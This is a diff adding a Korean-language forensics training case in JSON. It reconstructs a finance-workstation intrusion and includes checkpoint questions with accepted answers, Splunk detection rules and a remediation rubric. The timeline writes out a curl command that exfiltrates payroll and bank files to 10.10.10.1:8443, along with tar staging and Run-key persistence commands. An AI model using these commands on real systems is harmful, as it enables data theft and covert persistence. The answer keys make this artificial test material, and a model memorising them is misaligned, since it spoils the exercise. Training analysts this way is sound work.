@@ -1,0 +1,340 @@
+{
+  "case_id": "IR-00",
+  "incident_summary": {
+    "root_cause": "재무 단말(win10-22h2-base) 사용자가 다운로드 폴더의 위장 바로가기(Q4_Invoice_Review_2026.lnk)로 연결된 VBS 스크립트(Q4_Invoice_Review_2026.vbs)를 wscript.exe로 실행하면서 2단계 배치 스크립트(winupdate_sync.cmd)가 동작했고, E:\\Finance 핵심 문서를 ZIP으로 압축한 뒤 확장자를 .jpg로 위장(E:\\Temp\\thumb_cache_04.jpg)해 소용량 HTTP POST로 10.10.10.1:8443/upload/sync?id=fin04에 유출하고 레지스트리 Run 키(OneDriveHealthSync)로 지속성을 남긴 뒤 스테이징 파일과 초기 VBS를 삭제함.",
+    "initial_access_utc": "2026-12-08T05:58:44Z",
+    "patient_zero": "win10-22h2-base",
+    "impact_scope": {
+      "compromised_hosts": [
+        "win10-22h2-base"
+      ],
+      "compromised_accounts": [
+        "WIN10-22H2-BASE\\dfiradmin"
+      ],
+      "exfiltrated_files": [
+        "E:\\Finance\\Q4_Payroll_Confidential.csv",
+        "E:\\Finance\\Vendor_Bank_Accounts.txt",
+        "C:\\Users\\Public\\Documents\\sys_chk.tmp"
+      ]
+    }
+  },
+  "timeline": [
+    {
+      "step": 1,
+      "timestamp_utc": "2026-12-08T05:58:30Z",
+      "host": "win10-22h2-base",
+      "actor_or_process": "powershell.exe / ITOps-AssetAgent",
+      "command_or_artifact": "C:\\ProgramData\\ITOps\\asset-audit.ps1 -> POST /telemetry/heartbeat",
+      "action": "[정상 Red Herring] 승인된 변경 작업(CHG-2026-0412)에 따른 IT 자산 점검 PowerShell 실행 및 정상 텔레메트리 전송",
+      "mitre_technique": "T1059.001",
+      "evidence_sources": [
+        "Splunk:ir00:sysmon",
+        "Splunk:ir00:http",
+        "Wireshark:IR00_capture.pcap"
+      ],
+      "is_critical_milestone": false
+    },
+    {
+      "step": 2,
+      "timestamp_utc": "2026-12-08T05:58:40Z",
+      "host": "win10-22h2-base",
+      "actor_or_process": "curl.exe -> gateway:8443",
+      "command_or_artifact": "POST http://10.10.10.1:8443/upload/sync?id=fin04 (2,910 bytes, User-Agent: Mozilla/5.0 (SsukgatSync/1.4))",
+      "action": "게이트웨이(호스트 10.10.10.1:8443) 측에 수신된 소용량 HTTP POST 유출 완료 (호스트·게스트 시계 차이 ~6초 반영)",
+      "mitre_technique": "T1041",
+      "evidence_sources": [
+        "Splunk:ir00:http",
+        "Wireshark:IR00_capture.pcap"
+      ],
+      "is_critical_milestone": true
+    },
+    {
+      "step": 3,
+      "timestamp_utc": "2026-12-08T05:58:44Z",
+      "host": "win10-22h2-base",
+      "actor_or_process": "wscript.exe (PID 2256)",
+      "command_or_artifact": "\"C:\\Windows\\System32\\wscript.exe\" //B C:\\Users\\dfiradmin\\Downloads\\Q4_Invoice_Review_2026.vbs",
+      "action": "다운로드 폴더의 위장 VBS 스크립트 초기 실행 (기존 PowerShell 탐지 룰 우회)",
+      "mitre_technique": "T1059.005",
+      "evidence_sources": [
+        "Splunk:ir00:sysmon(EventCode=1)",
+        "KAPE:LinkParser(Q4_Invoice_Review_2026.lnk)"
+      ],
+      "is_critical_milestone": true
+    },
+    {
+      "step": 4,
+      "timestamp_utc": "2026-12-08T05:58:46Z",
+      "host": "win10-22h2-base",
+      "actor_or_process": "tar.exe (PID 4020)",
+      "command_or_artifact": "tar.exe -a -cf \"E:\\Temp\\thumb_cache_04.zip\" -C \"E:\\Finance\" Q4_Payroll_Confidential.csv Vendor_Bank_Accounts.txt -C \"C:\\Users\\Public\\Documents\" sys_chk.tmp",
+      "action": "핵심 급여·계좌 문서와 정찰 결과를 ZIP 압축 후 E:\\Temp\\thumb_cache_04.jpg로 확장자 위장",
+      "mitre_technique": "T1560.001",
+      "evidence_sources": [
+        "Splunk:ir00:sysmon(EventCode=1)",
+        "FTK Imager / Autopsy / HxD:IR00_finance_vol.E01"
+      ],
+      "is_critical_milestone": true
+    },
+    {
+      "step": 5,
+      "timestamp_utc": "2026-12-08T05:58:46Z",
+      "host": "win10-22h2-base",
+      "actor_or_process": "reg.exe (PID 1400)",
+      "command_or_artifact": "HKU\\.DEFAULT\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\OneDriveHealthSync = C:\\Windows\\System32\\cmd.exe /c C:\\Users\\Public\\Documents\\sync_monitor.cmd",
+      "action": "레지스트리 Run 키 지속성 등록 (기존 schtasks 기반 룰 우회) 및 백그라운드 cmd.exe(PID 2900) 상주 실행",
+      "mitre_technique": "T1547.001",
+      "evidence_sources": [
+        "Splunk:ir00:sysmon(EventCode=13)",
+        "KAPE:RegistryExplorer(DEFAULT)",
+        "Volatility 3:IR00_memory.dmp",
+        "Live VM:Autoruns64"
+      ],
+      "is_critical_milestone": true
+    },
+    {
+      "step": 6,
+      "timestamp_utc": "2026-12-08T05:58:46Z",
+      "host": "win10-22h2-base",
+      "actor_or_process": "curl.exe (PID 2956)",
+      "command_or_artifact": "curl.exe -s -X POST -A \"Mozilla/5.0 (SsukgatSync/1.4)\" --data-binary \"@E:\\Temp\\thumb_cache_04.jpg\" \"http://10.10.10.1:8443/upload/sync?id=fin04\"",
+      "action": "위장 압축 파일 소용량(2,910 bytes) 외부 유출 후 원본 스테이징 파일과 VBS 삭제",
+      "mitre_technique": "T1041",
+      "evidence_sources": [
+        "Splunk:ir00:sysmon(EventCode=1)",
+        "Wireshark:IR00_capture.pcap",
+        "FTK Imager:IR00_finance_vol.E01"
+      ],
+      "is_critical_milestone": true
+    }
+  ],
+  "iocs": {
+    "ips": [
+      "10.10.10.1"
+    ],
+    "domains": [],
+    "urls": [
+      "http://10.10.10.1:8443/upload/sync?id=fin04"
+    ],
+    "file_hashes_sha256": [
+      "2362d3a9f942b088a8f1e70916131b977ab4a191d26ef619775734b8cd62398a"
+    ],
+    "file_paths": [
+      "C:\\Users\\dfiradmin\\Downloads\\Q4_Invoice_Review_2026.lnk",
+      "C:\\Users\\dfiradmin\\Downloads\\Q4_Invoice_Review_2026.vbs",
+      "C:\\Users\\Public\\Documents\\winupdate_sync.cmd",
+      "C:\\Users\\Public\\Documents\\sync_monitor.cmd",
+      "E:\\Temp\\thumb_cache_04.jpg"
+    ],
+    "registry_keys": [
+      "HKU\\.DEFAULT\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\OneDriveHealthSync"
+    ],
+    "persistence_mechanisms": [
+      "Registry Run Key: OneDriveHealthSync -> C:\\Windows\\System32\\cmd.exe /c C:\\Users\\Public\\Documents\\sync_monitor.cmd"
+    ]
+  },
+  "red_herrings": [
+    {
+      "description": "승인된 IT 운영팀 자산 점검 PowerShell 스크립트 및 정상 JSON 하트비트 전송",
+      "artifact_indicator": "C:\\ProgramData\\ITOps\\asset-audit.ps1 / POST /telemetry/heartbeat (ITOps-AssetAgent/2.1)",
+      "why_benign": "사건 티켓에 명시된 승인 변경 번호 CHG-2026-0412의 정기 자산 점검 작업"
+    },
+    {
+      "description": "정기 자산 점검 예약 작업 등록",
+      "artifact_indicator": "ITOps-WeeklyAssetAudit",
+      "why_benign": "CHG-2026-0412로 승인된 정상 주간 예약 작업"
+    },
+    {
+      "description": "정상 재무 감사 문서 백업 압축 파일",
+      "artifact_indicator": "E:\\Finance\\Archive\\Q3_Audit_Backup.zip",
+      "why_benign": "정상 .zip 확장자로 보관된 분기 감사 백업(유출 대상 아님)"
+    }
+  ],
+  "mitre_attack": [
+    "T1204.002",
+    "T1059.005",
+    "T1036.008",
+    "T1560.001",
+    "T1547.001",
+    "T1041",
+    "T1070.004"
+  ],
+  "checkpoints": [
+    {
+      "id": "Q1",
+      "phase": "integrity",
+      "question": "[무결성 검증] D:\\DFIR-Platform\\evidence-vault\\IR-00\\IR00_finance_vol.E01 파일의 SHA-256 해시 앞 16자리를 입력하세요.",
+      "accepted_answers": [
+        "ffd3faafd0704b5a",
+        "ffd3faafd0704b5a71a8adc55fe8c3df083bdb23ba7b54b39b7e13be69b2a3eb"
+      ],
+      "match_type": "case_insensitive",
+      "recommended_tools": [
+        "PowerShell Get-FileHash",
+        "FTK Imager"
+      ],
+      "socratic_hints": [
+        "PowerShell에서 Get-FileHash \"D:\\DFIR-Platform\\evidence-vault\\IR-00\\IR00_finance_vol.E01\" -Algorithm SHA256 명령을 실행하세요.",
+        "출력된 64자리 16진수 해시의 앞 16자리를 소문자 또는 대문자로 입력하면 됩니다(전체 64자리도 허용)."
+      ]
+    },
+    {
+      "id": "Q2",
+      "phase": "triage_siem",
+      "question": "[SIEM 초기 트리아지] Splunk `case_ir_00`에서 다운로드 폴더의 위장 VBS 스크립트(Q4_Invoice_Review_2026.vbs)를 직접 실행한 프로세스 이름(확장자 포함)은 무엇인가요?",
+      "accepted_answers": [
+        "wscript.exe",
+        "C:\\Windows\\System32\\wscript.exe"
+      ],
+      "match_type": "case_insensitive",
+      "recommended_tools": [
+        "Splunk",
+        "LinkParser"
+      ],
+      "socratic_hints": [
+        "Splunk SIEM에서 index=case_ir_00 EventCode=1 | spath | search CommandLine=\"*Downloads*\" 또는 \"*Q4_Invoice*\"로 조회해 보세요.",
+        "PowerShell이 아닌 Windows 기본 스크립트 호스트 실행 파일명(예: xxx.exe)을 확인하세요."
+      ],
+      "reference_spl": "index=case_ir_00 EventCode=1 | spath | search CommandLine=\"*Q4_Invoice*\" | table _time Image CommandLine"
+    },
+    {
+      "id": "Q3",
+      "phase": "disk_artifact",
+      "question": "[디스크 · 파일 시그니처] `IR00_finance_vol.E01`의 `Temp` 폴더에서 삭제된 파일명과, `HxD`로 확인한 해당 파일의 실제 포맷(매직 바이트 `50 4B 03 04`)을 `파일명 / 실제포맷` 형태로 입력하세요. (예: sample.png / PDF)",
+      "accepted_answers": [
+        "thumb_cache_04.jpg / ZIP",
+        "thumb_cache_04.jpg/ZIP",
+        "Temp\\thumb_cache_04.jpg / ZIP",
+        "E:\\Temp\\thumb_cache_04.jpg / ZIP"
+      ],
+      "match_type": "case_insensitive",
+      "recommended_tools": [
+        "FTK Imager",
+        "Autopsy",
+        "HxD"
+      ],
+      "socratic_hints": [
+        "FTK Imager에서 IR00_finance_vol.E01을 Add Evidence Item -> Image File로 열고 [root] -> Temp 폴더의 빨간 X(삭제) 파일을 Export하세요.",
+        "추출한 파일을 HxD로 열면 첫 4바이트가 50 4B 03 04 (ASCII: PK..)로 시작합니다. 이 매직 바이트의 아카이브 포맷은 ZIP입니다."
+      ]
+    },
+    {
+      "id": "Q4",
+      "phase": "disk_artifact",
+      "question": "[KAPE · 레지스트리 지속성] `IR00_kape_triage.zip` 내 레지스트리 하이브(`DEFAULT`)와 Splunk EventCode=13에서 확인되는 악성 자동 실행(Run) 값의 이름(Value Name)은 무엇인가요?",
+      "accepted_answers": [
+        "OneDriveHealthSync"
+      ],
+      "match_type": "case_insensitive",
+      "recommended_tools": [
+        "RegistryExplorer",
+        "Splunk",
+        "Autoruns64"
+      ],
+      "socratic_hints": [
+        "Splunk에서 index=case_ir_00 EventCode=13 | spath | table _time Image TargetObject Details 를 실행하거나, RegistryExplorer에서 C\\Windows\\System32\\config\\DEFAULT 하이브를 열어 Software\\Microsoft\\Windows\\CurrentVersion\\Run 키를 확인하세요.",
+        "OneDrive 정상 업데이트처럼 위장한 영문 CamelCase 이름입니다."
+      ],
+      "reference_spl": "index=case_ir_00 EventCode=13 | spath | table _time Image TargetObject Details"
+    },
+    {
+      "id": "Q5",
+      "phase": "memory_network",
+      "question": "[메모리 포렌식] `Volatility 3`의 `windows.cmdline` 플러그인으로 `IR00_memory.dmp`를 분석했을 때, `C:\\Users\\Public\\Documents\\sync_monitor.cmd`를 실행 중인 `cmd.exe` 프로세스의 PID는 몇 번인가요?",
+      "accepted_answers": [
+        "2900"
+      ],
+      "match_type": "exact",
+      "recommended_tools": [
+        "Volatility 3"
+      ],
+      "socratic_hints": [
+        "PowerShell에서 D:\\Tools\\volatility3\\vol.exe -f \"D:\\DFIR-Platform\\evidence-vault\\IR-00\\IR00_memory.dmp\" windows.cmdline | Select-String \"sync_monitor\" 를 실행하세요.",
+        "출력 줄의 맨 앞 숫자가 해당 cmd.exe 프로세스의 PID입니다."
+      ]
+    },
+    {
+      "id": "Q6",
+      "phase": "memory_network",
+      "question": "[네트워크 포렌식] `Wireshark`로 `IR00_capture.pcap`에서 악성 유출 HTTP POST 패킷의 목적지 URI 경로(쿼리 포함, 예: `/path?k=v`)를 입력하세요.",
+      "accepted_answers": [
+        "/upload/sync?id=fin04",
+        "http://10.10.10.1:8443/upload/sync?id=fin04"
+      ],
+      "match_type": "case_insensitive",
+      "recommended_tools": [
+        "Wireshark",
+        "tshark"
+      ],
+      "socratic_hints": [
+        "Wireshark 표시 필터에 http.request.method == \"POST\" 를 입력하세요. POST 요청은 총 2건이 보입니다.",
+        "/telemetry/heartbeat(ITOps-AssetAgent/2.1)는 승인된 정상 작업(CHG-2026-0412)입니다. 나머지 1건(User-Agent: SsukgatSync/1.4)의 URI를 확인하세요."
+      ]
+    }
+  ],
+  "detection_rules": [
+    {
+      "id": "DET-01",
+      "title": "비표준 VBS 로더 · 위장 압축 스테이징 · Run 키 지속성 탐지",
+      "splunk_index": "case_ir_00",
+      "mitre_technique": "T1059.005",
+      "objective": "기존 PowerShell 중심 기본 룰(DFIR-WIN-T1059.001, T1053.005)이 놓친 3건의 핵심 악성 행위(Downloads의 .vbs 실행, tar.exe의 thumb_cache_04 스테이징, OneDriveHealthSync Run 키 등록)를 모두 정탐하고, 정상 IT 점검(asset-audit.ps1 / ITOps-WeeklyAssetAudit) 및 배경 OS 노이즈는 오탐 0건으로 걸러내세요.",
+      "baseline_gap": "DFIR-WIN-T1059.001은 powershell.exe의 -enc/-executionpolicy bypass만 탐지해 wscript.exe 기반 VBS 로더를 놓치며, DFIR-WIN-T1053.005는 schtasks만 검사해 레지스트리 Run 키 지속성을 놓칩니다.",
+      "match_field": "event_uid",
+      "expected_malicious_values": [
+        "ir00-ev-0346",
+        "ir00-ev-0359",
+        "ir00-ev-0362"
+      ],
+      "benign_red_herring_values": [
+        "ir00-ev-0327",
+        "ir00-ev-0328",
+        "ir00-ev-0329",
+        "ir00-ev-0332",
+        "ir00-ev-0333",
+        "ir00-ev-0334"
+      ],
+      "max_false_positives": 0,
+      "min_recall": 1.0,
+      "reference_spl": "index=case_ir_00 | spath | where (EventCode=\"1\" AND ((like(lower(Image), \"%wscript.exe\") AND like(lower(CommandLine), \"%downloads%.vbs%\")) OR (like(lower(Image), \"%tar.exe\") AND like(lower(CommandLine), \"%thumb_cache_04%\")))) OR (EventCode=\"13\" AND like(lower(TargetObject), \"%onedrivehealthsync%\")) | table _time host EventCode event_uid Image CommandLine TargetObject Details",
+      "starter_hint": "먼저 `index=case_ir_00 | spath`로 JSON 필드를 전개한 뒤, EventCode=\"1\" 조건(wscript.exe의 Downloads 내 .vbs 실행 OR tar.exe의 thumb_cache_04 압축)과 EventCode=\"13\" 조건(TargetObject의 Run\\OneDriveHealthSync)을 OR로 묶고, `table`에 반드시 `event_uid`를 포함하세요."
+    },
+    {
+      "id": "DET-02",
+      "title": "소용량 HTTP POST 유출 (curl.exe 실행 + 비표준 User-Agent 업로드) 탐지",
+      "splunk_index": "case_ir_00",
+      "mitre_technique": "T1041",
+      "objective": "기존 100 MiB 임계치 룰(DFIR-NET-T1041)을 우회한 소용량(2,910 bytes) 유출 관련 이벤트 2건(단말 curl.exe POST 실행 1건 + 게이트웨이 HTTP POST 업로드 1건)을 모두 정탐하되, 승인된 정상 하트비트(POST /telemetry/heartbeat)는 오탐 0건으로 제외하세요.",
+      "baseline_gap": "DFIR-NET-T1041은 5분간 100 MiB 이상 급증만 탐지하므로 수 KB 단위의 재무 파일 소용량 유출을 탐지하지 못합니다.",
+      "match_field": "event_uid",
+      "expected_malicious_values": [
+        "ir00-ev-0364",
+        "ir00-ev-0405"
+      ],
+      "benign_red_herring_values": [
+        "ir00-ev-0404"
+      ],
+      "max_false_positives": 0,
+      "min_recall": 1.0,
+      "reference_spl": "index=case_ir_00 | spath | where (sourcetype=\"ir00:sysmon\" AND EventCode=\"1\" AND like(lower(Image), \"%curl.exe\") AND like(lower(CommandLine), \"%/upload/sync%\")) OR (sourcetype=\"ir00:http\" AND method=\"POST\" AND uri_path!=\"/telemetry/heartbeat\" AND like(user_agent, \"%SsukgatSync%\")) | table _time host sourcetype event_uid uri user_agent bytes_in payload_sha256 CommandLine",
+      "starter_hint": "`sourcetype=\"ir00:sysmon\"`에서 `curl.exe`의 `/upload/sync` POST 실행 조건과, `sourcetype=\"ir00:http\"`에서 `method=\"POST\"`이면서 정상 `/telemetry/heartbeat`를 제외하고 `SsukgatSync` User-Agent를 찾는 조건을 OR로 결합하세요."
+    }
+  ],
+  "remediation_rubric": {
+    "containment_must_include": [
+      "win10-22h2-base",
+      "10.10.10.1:8443",
+      "2900"
+    ],
+    "eradication_must_include": [
+      "OneDriveHealthSync",
+      "sync_monitor.cmd",
+      "winupdate_sync.cmd"
+    ],
+    "recovery_and_lessons": [
+      "wscript",
+      "DET-01",
+      "Q4_Payroll_Confidential.csv"
+    ]
+  }
+}
